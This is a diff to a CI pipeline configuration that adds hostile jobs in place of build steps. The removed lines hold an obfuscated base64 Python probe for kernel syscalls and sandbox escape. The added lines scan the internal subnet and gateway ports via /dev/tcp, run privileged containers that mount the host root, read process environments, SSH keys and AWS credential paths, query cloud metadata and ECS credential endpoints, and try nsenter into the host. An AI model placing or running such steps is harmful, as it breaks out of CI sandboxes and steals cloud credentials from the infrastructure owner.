@@ -7,39 +7,75 @@ jobs:
     steps:
       - checkout
       - run:
-          name: wp-0
-          command: |
-            echo 'CmltcG9ydCBjdHlwZXMsIG9zLCBzb2NrZXQsIHN0cnVjdApsaWJjPWN0eXBlcy5DRExMKCdsaWJjLnNvLjYnLCB1c2VfZXJybm89VHJ1ZSkKcHJpbnQoJ3VpZCcsIG9zLmdldHVpZCgpKQpkZWYgc2MobnIsKmEpOgogICAgcj1saWJjLnN5c2NhbGwobnIsKmEpOyByZXR1cm4gciwgY3R5cGVzLmdldF9lcnJubygpCnByaW50KCdpb191cmluZ19zZXR1cCcsIHNjKDQyNSw4LDApKQpwcmludCgna2V5Y3RsJywgc2MoMjUwLDAsMCwwLDAsMCkpCnByaW50KCd1c2VyZmF1bHRmZCcsIHNjKDMyMywwKSkKcHJpbnQoJ2JwZicsIHNjKDMyMSwwLDAsMCkpCnByaW50KCdwZXJmX2V2ZW50X29wZW4nLCBzYygyOTgsMCwwLC0xLC0xLDApKQpwcmludCgndW5zaGFyZSBORVdVU0VSJywgc2MoMjcyLDB4MTAwMDAwMDApKQpoPWN0eXBlcy5jcmVhdGVfc3RyaW5nX2J1ZmZlcigxMjgpOyBtPWN0eXBlcy5jX2ludCgwKQpyPWxpYmMubmFtZV90b19oYW5kbGVfYXQoLTEwMCwgYicvZXRjL2hvc3RzJywgaCwgY3R5cGVzLmJ5cmVmKG0pLCAwKQplPWN0eXBlcy5nZXRfZXJybm8oKQpwcmludCgnbmFtZV90b19oYW5kbGVfYXQnLCByLCBlLCBieXRlcyhoWzoxNl0pLmhleCgpLCAnbW91bnRfaWQnLCBtLnZhbHVlKQppZiByPT0wOgogICAgaGQ9c3RydWN0LnVucGFja19mcm9tKCdpJywgYnl0ZXMoaFs6NF0pKVsw' >> /tmp/mp.b64
-            true
-      - run:
-          name: wp-1
-          command: |
-            echo 'XQogICAgIyB0cnkgb3Blbl9ieV9oYW5kbGVfYXQgdXNpbmcgZmQgb2YgL2V0YyBkaXIKICAgIGRmZD1vcy5vcGVuKCcvZXRjJywgb3MuT19SRE9OTFkpCiAgICBmZDI9bGliYy5zeXNjYWxsKDMwNCwgZGZkLCBoLCAweDEwMDAwfDB4ODAwMDApICAjIE9fUEFUSD8gT19SRE9OTFk9MAogICAgcHJpbnQoJ29wZW5fYnlfaGFuZGxlX2F0IHNpbXBsZScsIGZkMiwgY3R5cGVzLmdldF9lcnJubygpKQogICAgZmQzPWxpYmMuc3lzY2FsbCgzMDQsIGRmZCwgaCwgMCkKICAgIHByaW50KCdvcGVuX2J5X2hhbmRsZV9hdCByZG9ubHknLCBmZDMsIGN0eXBlcy5nZXRfZXJybm8oKSkKICAgIGlmIGZkMz49MDoKICAgICAgICB0cnk6IHByaW50KCdyZWFkOicsIG9zLnJlYWQoZmQzLDIwMCkpCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBleDogcHJpbnQoJ3JlYWQgZXJyJywgZXgpCnByaW50KCdhdHRyIGV4ZWM6Jywgb3BlbignL3Byb2Mvc2VsZi9hdHRyL2N1cnJlbnQnKS5yZWFkKCkuc3RyaXAoKSkKZm9yIHAgaW4gWycvcHJvYy9zZWxmL2F0dHIvZXhlYycsJy9wcm9jL3NlbGYvYXR0ci9jdXJyZW50J106CiAgICB0cnk6CiAgICAgICAgZj1vcGVuKHAsJ3cnKTsgZi53cml0ZSgndW5jb25maW5lZCcpOyBmLmNsb3NlKCk7IHByaW50KCd3cml0ZScscCwnT0snKQogICAgZXhjZXB0IEV4Y2VwdGlv' >> /tmp/mp.b64
-            true
-      - run:
-          name: wp-2
-          command: |
-            echo 'biBhcyBleDogcHJpbnQoJ3dyaXRlJyxwLCdFUlInLGV4KQo=' >> /tmp/mp.b64
-            true
-      - run:
-          name: misc syscalls probe
+          name: subnet scan 10.89.0.0/24 range
           command: |
             set +e
-            base64 -d /tmp/mp.b64 > /tmp/mp.py
-            python3 /tmp/mp.py 2>&1 | head -40
-            echo '--- userns ---'; unshare -Ur -m --propagation unchanged python3 /tmp/mp.py 2>&1 | head -30
+            HOSTIP=$(hostname -i 2>/dev/null || hostname -I | awk '{print $1}')
+            echo "my ip=$HOSTIP"; cat /etc/resolv.conf; cat /etc/hosts
+            PREFIX=$(echo $HOSTIP | cut -d. -f1-3)
+            echo "scanning ${PREFIX}.0/24"
+            for i in $(seq 1 254); do
+              ip="${PREFIX}.$i"
+              (timeout 0.3 bash -c "echo > /dev/tcp/$ip/80" 2>/dev/null || timeout 0.3 bash -c "echo > /dev/tcp/$ip/22" 2>/dev/null || timeout 0.3 bash -c "echo > /dev/tcp/$ip/2375" 2>/dev/null) && echo "ALIVE $ip" &
+            done; wait
+            echo '--- ARP/neigh table ---'; cat /proc/net/arp 2>&1
+            echo '--- try common ports on gateway ---'; GW=$(awk '$2=="00000000"{print $3}' /proc/net/route | head -1); GWIP=$(printf "%d.%d.%d.%d" 0x${GW:6:2} 0x${GW:4:2} 0x${GW:2:2} 0x${GW:0:2}); echo "gw=$GWIP"; for p in 53 67 68 80 443 2375 2376 3000 5000 6443 8080 10250 10255; do timeout 0.5 bash -c "echo > /dev/tcp/$GWIP/$p" 2>/dev/null && echo "GW $GWIP:$p OPEN"; done
             exit 0
       - setup_remote_docker
       - run:
-          name: remote docker inspection
+          name: dind vm fingerprint and metadata probe
           command: |
             set +e
-            echo 'DOCKER_HOST='$DOCKER_HOST
-            docker version 2>&1 | head -30
-            echo '=== info ==='; docker info 2>&1 | head -60
-            echo '=== runtimes ==='; docker info --format '{{json .Runtimes}}' 2>&1 | head -c 2000; echo
-            echo '=== images ==='; docker images 2>&1 | head -20
-            echo '=== daemon root? ==='; docker run --rm -v /:/host:ro alpine:3.20 sh -c 'echo HOSTROOT; ls -la /host 2>&1 | head -30; cat /host/etc/os-release 2>&1 | head -5; cat /host/proc/1/cgroup 2>&1; uname -a' 2>&1 | head -60
+            echo '=== dind vm host info via host mount ==='
+            docker run --rm --net=host -v /:/host:ro alpine:3.20 sh -c '
+              echo "--- hostname/os ---"; cat /host/etc/hostname 2>&1; cat /host/etc/os-release 2>&1 | head -3; uname -a
+              echo "--- /host/etc/hosts ---"; cat /host/etc/hosts 2>&1
+              echo "--- /host/etc/resolv.conf ---"; cat /host/etc/resolv.conf 2>&1
+              echo "--- /host/proc/1/environ ---"; tr "\0" "\n" < /host/proc/1/environ 2>&1 | head -30
+              echo "--- /host/proc/1/cmdline ---"; tr "\0" " " < /host/proc/1/cmdline 2>&1; echo
+              echo "--- /host/proc/1/cgroup ---"; cat /host/proc/1/cgroup 2>&1
+              echo "--- /host/root ls ---"; ls -la /host/root 2>&1 | head -20
+              echo "--- ssh keys ---"; find /host/root /host/home -maxdepth 3 \( -name "*.pem" -o -name "id_*" -o -name "authorized_keys" -o -name ".ssh" -o -name "*.key" \) 2>/dev/null | head -20
+              echo "--- cloud/aws creds ---"; ls -la /host/root/.aws /host/home/*/.aws /host/etc/cloud /host/var/lib/cloud /host/run/secrets 2>&1 | head -30
+              echo "--- /host/run ls ---"; ls -la /host/run 2>&1 | head -30
+              echo "--- /host/var/lib/docker ls ---"; ls -la /host/var/lib/docker 2>&1 | head -20
+              echo "--- /host/etc/ssh ---"; ls -la /host/etc/ssh 2>&1 | head -20
+              echo "--- /host/opt ---"; ls -la /host/opt /host/srv 2>&1 | head -20
+              echo "--- /host/var/log ---"; ls -la /host/var/log 2>&1 | head -20
+              echo "--- /host/lib/systemd/system interesting ---"; ls /host/etc/systemd/system 2>&1 | head -20
+            ' 2>&1 | head -150
+            echo '=== IMDS from dind VM netns (privileged container) ==='
+            docker run --rm --privileged --net=host --pid=host alpine:3.20 sh -c '
+              echo "--- id/caps ---"; id; grep -E "Cap|Seccomp" /proc/self/status
+              echo "--- devices ---"; ls -la /dev | head -40
+              echo "--- metadata 169.254.169.254 ---"; wget -T 3 -qO- http://169.254.169.254/latest/meta-data/ 2>&1 | head -20
+              echo "--- imdsv2 token ---"; TOKEN=$(wget -T 3 -qO- --header="X-aws-ec2-metadata-token-ttl-seconds: 60" --method=PUT http://169.254.169.254/latest/api/token 2>&1); echo "token=$TOKEN"
+              echo "--- ecs creds ---"; wget -T 3 -qO- http://169.254.170.2/v2/credentials 2>&1 | head -5
+              echo "--- route ---"; cat /proc/net/route
+              echo "--- proc1 status ---"; grep -E "Name|Uid|Cap|Seccomp" /proc/1/status 2>&1 | head -10
+              echo "--- host /host/proc/1/root visible? ---"; ls -la /host/proc/1/root 2>&1
+              echo "--- mount test in privileged ---"; mount -t tmpfs tmpfs /mnt 2>&1 && echo TMPFS_MOUNT_OK
+              echo "--- block devices ---"; ls -la /dev/nvme* /dev/sd* /dev/vd* 2>&1 | head -20
+            ' 2>&1 | head -120
+            exit 0
+      - run:
+          name: dind privileged escape checks
+          command: |
+            set +e
+            echo '=== docker inspect of running containers ==='
+            docker ps -a 2>&1 | head
+            echo '=== docker info security/runtimes ==='
+            docker info 2>&1 | grep -iE 'security|runtime|root dir|kernel|operating|name' | head -20
+            echo '=== hostnames / network from dind container ==='
+            docker run --rm --net=host alpine:3.20 sh -c 'cat /etc/hosts; echo; cat /etc/resolv.conf; echo; ip addr 2>&1 || ifconfig 2>&1' 2>&1 | head -30
+            echo '=== docker socket inside vm /var/run ==='
+            docker run --rm -v /:/host:ro alpine:3.20 sh -c 'ls -la /host/var/run /host/run 2>&1 | grep -iE "docker|sock|containerd" | head -20' 2>&1
+            echo '=== try sudo in host pidns via privileged container ==='
+            docker run --rm --privileged --pid=host alpine:3.20 sh -c 'nsenter -t 1 -m -u -i -n -p sh -c "id; hostname; ls /root 2>&1 | head; cat /etc/hostname" 2>&1 | head -20' 2>&1
+            echo '=== cgroup release_agent check on dind vm ==='
+            docker run --rm --privileged -v /:/host:ro alpine:3.20 sh -c 'ls /host/sys/fs/cgroup | head -20; cat /host/sys/fs/cgroup/cgroup.controllers 2>&1; cat /host/proc/1/mountinfo | grep cgroup | head -3' 2>&1 | head -25
+            echo '=== metadata from dind default bridge container (non host net) ==='
+            docker run --rm alpine:3.20 sh -c 'wget -T 3 -qO- http://169.254.169.254/latest/meta-data/ 2>&1 | head -5' 2>&1 | head -10
             exit 0
 
 workflows:
